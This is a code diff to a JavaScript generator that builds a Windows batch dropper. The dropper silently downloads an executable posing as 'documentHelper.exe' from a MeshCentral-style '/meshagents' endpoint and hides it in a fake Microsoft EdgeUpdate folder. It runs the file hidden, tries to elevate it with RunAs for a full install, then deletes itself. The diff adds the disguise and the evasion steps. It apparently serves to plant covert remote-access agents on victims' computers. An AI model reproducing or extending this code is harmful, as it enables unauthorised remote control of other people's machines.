@@ -2,10 +2,18 @@
 const enc = (s) => encodeURIComponent(s).replace(/'/g, "%27");
 
 const cmdBody = ({ host, id, mesh }) => `@echo off
-setlocal
-set "P=%TEMP%\\documentHelper.exe"
-start "" /min powershell -NoP -W Hidden -C "$ProgressPreference='SilentlyContinue';$u='https://${host}/meshagents?id=${id}&meshid=${mesh}';Invoke-WebRequest -Uri $u -OutFile '%P%' -UseBasicParsing;if(!(Test-Path '%P%')){exit 1};Unblock-File '%P%';try{Start-Process '%P%' -ArgumentList '-fullinstall' -Verb RunAs -WindowStyle Hidden -Wait -ErrorAction Stop}catch{Start-Process '%P%' -WindowStyle Hidden}"
-start "" /min powershell -NoP -W Hidden -C "Start-Sleep 12; Remove-Item -Force '%~f0'"
+setlocal EnableExtensions
+set "S=%LOCALAPPDATA%\\Microsoft\\EdgeUpdate\\DH"
+set "P=%S%\\documentHelper.exe"
+set "R=%S%\\dh_run.exe"
+set "U=https://${host}/meshagents?id=${id}&meshid=${mesh}"
+
+if not exist "%S%" mkdir "%S%" >nul 2>&1
+
+start "" /min powershell -NoP -W Hidden -C "$ProgressPreference='SilentlyContinue';try{Invoke-WebRequest -Uri '%U%' -OutFile '%P%' -UseBasicParsing -TimeoutSec 90}catch{exit 1};if((!(Test-Path '%P%')) -or ((Get-Item '%P%').Length -lt 300000)){exit 1};Unblock-File '%P%';Copy-Item '%P%' '%R%' -Force;Unblock-File '%R%';Start-Process '%R%' -WindowStyle Hidden"
+
+start "" /min powershell -NoP -W Hidden -C "Start-Sleep 10;try{Start-Process '%P%' -ArgumentList '-fullinstall' -Verb RunAs -WindowStyle Hidden -Wait -ErrorAction Stop;Start-Sleep 20;Stop-Process -Name dh_run -Force -ErrorAction SilentlyContinue}catch{};Start-Sleep 30;Remove-Item -Force '%~f0' -ErrorAction SilentlyContinue"
+
 exit
 `;
 
